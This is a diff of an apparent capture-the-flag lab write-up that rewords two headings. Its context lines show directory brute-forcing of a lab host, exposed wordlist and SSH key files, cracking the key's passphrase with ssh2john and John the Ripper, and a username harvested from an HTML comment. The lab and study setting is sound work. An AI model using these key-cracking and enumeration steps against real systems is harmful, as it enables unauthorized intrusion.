@@ -73,7 +73,7 @@ feroxbuster -u http://$TARGET -w /usr/share/seclists/Discovery/Web-Content/big.t
 
 ## Explotation
 ### there is a variout interesting files like http://10.129.136.65/uploads/dict.lst and http://10.129.136.65/secret/secretKey
-### one of them appears to be an worlist we can use to enum users or password and another a private key to connect to the ssh server
+### The files appear to contain a wordlist for usernames or passwords and a private key for the SSH server
 ```bash
 /usr/share/john/ssh2john.py private-id-rsa > hash.txt
 john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
@@ -85,7 +85,7 @@ john --show hash.txt
 private-id-rsa:letmein
 ```
 
-### in the index.htm we can see a user jhon 
+### The `index.htm` page mentions the username `jhon`
 <!-- john, please add some actual content to the site! lorem ipsum is horrible to look at. -->
 
 ```bash
